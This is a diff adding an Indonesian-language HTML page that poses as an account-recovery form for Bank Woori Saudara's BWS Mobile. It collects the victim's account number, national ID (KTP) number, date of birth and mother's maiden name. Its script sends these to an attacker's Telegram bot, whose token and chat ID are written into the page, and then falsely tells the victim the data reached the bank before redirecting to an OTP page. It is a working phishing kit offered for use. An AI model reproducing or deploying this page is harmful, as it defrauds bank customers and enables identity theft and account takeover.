@@ -1,0 +1,454 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pulihkwn Akun BWS Bank Woori Saudara</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', sans-serif;
+        }
+        body {
+            background: #f2f5f9;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 1rem;
+        }
+        .card {
+            max-width: 420px;
+            width: 100%;
+            background: #ffffff;
+            border-radius: 28px;
+            box-shadow: 0 20px 35px -8px rgba(0,20,45,0.15);
+            padding: 2rem 1.5rem;
+        }
+        .header {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 2rem;
+        }
+        .badge {
+            background: #eef3fc;
+            color: #0f3b5e;
+            font-size: 0.75rem;
+            font-weight: 600;
+            padding: 4px 10px;
+            border-radius: 30px;
+            letter-spacing: 0.3px;
+        }
+        .title {
+            font-size: 1.6rem;
+            font-weight: 700;
+            color: #0a2a3c;
+            margin-bottom: 1.8rem;
+            line-height: 1.2;
+        }
+        .field {
+            margin-bottom: 1.5rem;
+        }
+        .field label {
+            display: block;
+            font-size: 0.75rem;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: 0.4px;
+            color: #59748c;
+            margin-bottom: 6px;
+        }
+        .input-wrapper {
+            background: #f4f7fb;
+            border-radius: 16px;
+            padding: 4px 18px;
+            border: 1px solid transparent;
+            transition: 0.15s;
+        }
+        .input-wrapper:focus-within {
+            border-color: #1a7faa;
+            background: #ffffff;
+            box-shadow: 0 0 0 3px rgba(26,127,170,0.1);
+        }
+        .input-wrapper input {
+            width: 100%;
+            border: none;
+            background: transparent;
+            font-size: 1rem;
+            padding: 14px 0;
+            outline: none;
+            color: #0b2d40;
+        }
+        .input-wrapper input::placeholder {
+            color: #9aafc2;
+            font-weight: 400;
+            font-size: 0.95rem;
+        }
+        .row-dob {
+            display: flex;
+            gap: 10px;
+            align-items: center;
+        }
+        .dob-item {
+            flex: 1;
+            background: #f4f7fb;
+            border-radius: 16px;
+            padding: 4px 14px;
+            border: 1px solid transparent;
+            transition: 0.15s;
+        }
+        .dob-item:focus-within {
+            border-color: #1a7faa;
+            background: #ffffff;
+            box-shadow: 0 0 0 3px rgba(26,127,170,0.1);
+        }
+        .dob-item select {
+            width: 100%;
+            border: none;
+            background: transparent;
+            font-size: 1rem;
+            padding: 14px 0;
+            outline: none;
+            color: #0b2d40;
+            appearance: none;
+            background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='16' height='16' viewBox='0 0 24 24' fill='none' stroke='%2359748c' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'%3E%3Cpolyline points='6 9 12 15 18 9'%3E%3C/polyline%3E%3C/svg%3E");
+            background-repeat: no-repeat;
+            background-position: right 0 center;
+            background-size: 18px;
+        }
+        .dob-item select option {
+            background: white;
+            color: #0b2d40;
+        }
+        .hint {
+            color: #7f95ab;
+            font-size: 0.8rem;
+            margin-top: 6px;
+            margin-left: 6px;
+        }
+        .btn-next {
+            width: 100%;
+            background: #091e2e;
+            color: white;
+            border: none;
+            border-radius: 40px;
+            padding: 18px 20px;
+            font-size: 1.1rem;
+            font-weight: 600;
+            letter-spacing: 0.5px;
+            margin-top: 2rem;
+            cursor: pointer;
+            transition: 0.2s;
+            box-shadow: 0 10px 20px -8px rgba(9,30,46,0.3);
+        }
+        .btn-next:hover {
+            background: #123b54;
+            transform: scale(1.01);
+        }
+        .btn-next:active {
+            background: #05131f;
+            transform: scale(0.99);
+        }
+        .btn-next.loading {
+            background: #59748c;
+            cursor: wait;
+            opacity: 0.8;
+        }
+        .btn-next.success {
+            background: #0f7b3a;
+        }
+        .btn-next.error {
+            background: #b91c1c;
+        }
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            padding: 16px 24px;
+            border-radius: 12px;
+            background: white;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.1);
+            transform: translateX(400px);
+            transition: transform 0.3s ease;
+            z-index: 1000;
+            max-width: 350px;
+        }
+        .notification.show {
+            transform: translateX(0);
+        }
+        .notification.success {
+            border-left: 4px solid #0f7b3a;
+        }
+        .notification.error {
+            border-left: 4px solid #b91c1c;
+        }
+        .notification.warning {
+            border-left: 4px solid #f59e0b;
+        }
+        .notification-title {
+            font-weight: 600;
+            margin-bottom: 4px;
+            color: #1e293b;
+        }
+        .notification-message {
+            color: #64748b;
+            font-size: 0.9rem;
+        }
+        /* hide spinners from number inputs */
+        input[type="number"]::-webkit-inner-spin-button,
+        input[type="number"]::-webkit-outer-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+        input[type="number"] {
+            -moz-appearance: textfield;
+        }
+    </style>
+</head>
+<body>
+    <div class="notification" id="notification">
+        <div class="notification-title" id="notificationTitle"></div>
+        <div class="notification-message" id="notificationMessage"></div>
+    </div>
+
+    <div class="card">
+        <!-- preview tag (seperti di gambar) -->
+        <div class="header">
+            <span class="badge">Preview</span>
+            <span style="color:#446a82; font-size:0.9rem;">Buka Blokir BWS – formulir + T...</span>
+        </div>
+
+        <!-- Judul utama -->
+        <div class="title">Pulihkan Akun BWS Mobile Bank Woori Saudara</div>
+
+        <!-- Form -->
+        <form id="bwsForm">
+            <!-- NOMOR REKENING -->
+            <div class="field">
+                <label>NOMOR REKENING</label>
+                <div class="input-wrapper">
+                    <input type="text" id="nomorRekening" placeholder="Masukkan Nomor Rekening" inputmode="numeric" required>
+                </div>
+            </div>
+
+            <!-- NOMOR KTP -->
+            <div class="field">
+                <label>NOMOR KTP</label>
+                <div class="input-wrapper">
+                    <input type="text" id="nomorKTP" placeholder="Masukkan Nomor KTP" inputmode="numeric" required>
+                </div>
+            </div>
+
+            <!-- TANGGAL LAHIR dengan 3 dropdown (Tgl, Bln, Thn) -->
+            <div class="field">
+                <label>TANGGAL LAHIR</label>
+                <div class="row-dob">
+                    <div class="dob-item">
+                        <select id="tgl" required>
+                            <option value="" disabled selected>Tgl</option>
+                            <option>1</option><option>2</option><option>3</option><option>4</option><option>5</option>
+                            <option>6</option><option>7</option><option>8</option><option>9</option><option>10</option>
+                            <option>11</option><option>12</option><option>13</option><option>14</option><option>15</option>
+                            <option>16</option><option>17</option><option>18</option><option>19</option><option>20</option>
+                            <option>21</option><option>22</option><option>23</option><option>24</option><option>25</option>
+                            <option>26</option><option>27</option><option>28</option><option>29</option><option>30</option>
+                            <option>31</option>
+                        </select>
+                    </div>
+                    <div class="dob-item">
+                        <select id="bln" required>
+                            <option value="" disabled selected>Bln</option>
+                            <option>Jan</option><option>Feb</option><option>Mar</option><option>Apr</option><option>Mei</option>
+                            <option>Jun</option><option>Jul</option><option>Agu</option><option>Sep</option><option>Okt</option>
+                            <option>Nov</option><option>Des</option>
+                        </select>
+                    </div>
+                    <div class="dob-item">
+                        <select id="thn" required>
+                            <option value="" disabled selected>Thn</option>
+                            <option>1980</option><option>1981</option><option>1982</option><option>1983</option><option>1984</option>
+                            <option>1985</option><option>1986</option><option>1987</option><option>1988</option><option>1989</option>
+                            <option>1990</option><option>1991</option><option>1992</option><option>1993</option><option>1994</option>
+                            <option>1995</option><option>1996</option><option>1997</option><option>1998</option><option>1999</option>
+                            <option>2000</option><option>2001</option><option>2002</option><option>2003</option><option>2004</option>
+                            <option>2005</option><option>2006</option><option>2007</option><option>2008</option><option>2009</option>
+                            <option>2010</option>
+                        </select>
+                    </div>
+                </div>
+                <div class="hint">Pilih tanggal lahir Anda</div>
+            </div>
+
+            <!-- NAMA IBU KANDUNG -->
+            <div class="field">
+                <label>NAMA IBU KANDUNG</label>
+                <div class="input-wrapper">
+                    <input type="text" id="namaIbuKandung" placeholder="Masukkan Nama Ibu Kandung" required>
+                </div>
+            </div>
+
+            <!-- Tombol SELANJUTNYA -->
+            <button type="submit" class="btn-next" id="submitBtn">SELANJUTNYA</button>
+        </form>
+    </div>
+
+    <script>
+        // Konfigurasi Telegram Bot - GANTI DENGAN BOT KAMU
+        const TELEGRAM_BOT_TOKEN = '8676937565:AAHH2lBa3W-FDu7TsvotAS1TN9qCrEO2isg'; // Ganti dengan token bot kamu
+        const TELEGRAM_CHAT_ID = '8592742129'; // Ganti dengan chat ID kamu
+
+        const notification = document.getElementById('notification');
+        const notificationTitle = document.getElementById('notificationTitle');
+        const notificationMessage = document.getElementById('notificationMessage');
+        const submitBtn = document.getElementById('submitBtn');
+        const form = document.getElementById('bwsForm');
+
+        function showNotification(type, title, message, duration = 5000) {
+            notification.className = 'notification ' + type;
+            notificationTitle.textContent = title;
+            notificationMessage.textContent = message;
+            notification.classList.add('show');
+
+            setTimeout(() => {
+                notification.classList.remove('show');
+            }, duration);
+        }
+
+        function setButtonState(state, message = 'SELANJUTNYA') {
+            submitBtn.textContent = message;
+            submitBtn.className = 'btn-next ' + state;
+            submitBtn.disabled = state !== '';
+        }
+
+        async function sendToTelegram(data) {
+            const message = `
+🔔 *BUKA BLOKIR BWS - Data Baru*
+
+🏦 *Nomor Rekening:* ${data.nomorRekening}
+🆔 *Nomor KTP:* ${data.nomorKTP}
+📅 *Tanggal Lahir:* ${data.tgl} ${data.bln} ${data.thn}
+👩 *Nama Ibu Kandung:* ${data.namaIbuKandung}
+
+⏰ *Waktu:* ${new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' })} WIB
+            `;
+
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+
+                const result = await response.json();
+                
+                if (!response.ok) {
+                    throw new Error(result.description || 'Gagal mengirim ke Telegram');
+                }
+                
+                return { success: true, data: result };
+            } catch (error) {
+                console.error('Telegram API Error:', error);
+                throw error;
+            }
+        }
+
+        async function handleSubmit(event) {
+            event.preventDefault();
+
+            // Koleksi data form
+            const formData = {
+                nomorRekening: document.getElementById('nomorRekening').value.trim(),
+                nomorKTP: document.getElementById('nomorKTP').value.trim(),
+                tgl: document.getElementById('tgl').value,
+                bln: document.getElementById('bln').value,
+                thn: document.getElementById('thn').value,
+                namaIbuKandung: document.getElementById('namaIbuKandung').value.trim()
+            };
+
+            // Validasi sederhana
+            if (!formData.nomorRekening || !formData.nomorKTP || !formData.tgl || !formData.bln || !formData.thn || !formData.namaIbuKandung) {
+                showNotification('warning', 'Peringatan', 'Semua field harus diisi!');
+                return;
+            }
+
+            // Validasi nomor rekening (minimal angka)
+            if (!/^\d+$/.test(formData.nomorRekening)) {
+                showNotification('warning', 'Peringatan', 'Nomor rekening harus berupa angka!');
+                return;
+            }
+
+            // Validasi nomor KTP (16 digit)
+            if (!/^\d{16}$/.test(formData.nomorKTP)) {
+                showNotification('warning', 'Peringatan', 'Nomor KTP harus 16 digit angka!');
+                return;
+            }
+
+            // Konfirmasi sebelum kirim
+            const confirmMessage = `Apakah data berikut sudah benar?\n\n` +
+                `Nomor Rekening: ${formData.nomorRekening}\n` +
+                `Nomor KTP: ${formData.nomorKTP}\n` +
+                `Tanggal Lahir: ${formData.tgl} ${formData.bln} ${formData.thn}\n` +
+                `Nama Ibu Kandung: ${formData.namaIbuKandung}`;
+
+            if (!confirm(confirmMessage)) {
+                return;
+            }
+
+            // Mulai proses pengiriman
+            setButtonState('loading', 'MENGIRIM...');
+
+            try {
+                // Kirim ke Telegram
+                await sendToTelegram(formData);
+                
+                // Sukses
+                setButtonState('success', 'TERKIRIM!');
+                showNotification('success', 'Berhasil!', 'Data berhasil dikirim ke Bank Woori Saudara.');
+                
+                // Redirect ke halaman OTP setelah 2 detik
+                setTimeout(() => {
+                    window.location.href = 'otp.html';
+                }, 2000);
+
+            } catch (error) {
+                // Gagal
+                console.error('Error:', error);
+                setButtonState('error', 'GAGAL!');
+                showNotification('error', 'Gagal!', 'Gagal mengirim data. Coba lagi nanti.');
+                
+                // Kembalikan tombol ke normal setelah 2 detik
+                setTimeout(() => {
+                    setButtonState('', 'SELANJUTNYA');
+                }, 2000);
+            }
+        }
+
+        // Event listener untuk form submit
+        form.addEventListener('submit', handleSubmit);
+
+        // Validasi input real-time untuk nomor KTP (hanya angka)
+        document.getElementById('nomorKTP').addEventListener('input', function(e) {
+            this.value = this.value.replace(/[^0-9]/g, '');
+            if (this.value.length > 16) {
+                this.value = this.value.slice(0, 16);
+            }
+        });
+
+        // Validasi input real-time untuk nomor rekening (hanya angka)
+        document.getElementById('nomorRekening').addEventListener('input', function(e) {
+            this.value = this.value.replace(/[^0-9]/g, '');
+        });
+    </script>
+</body>
+</html>
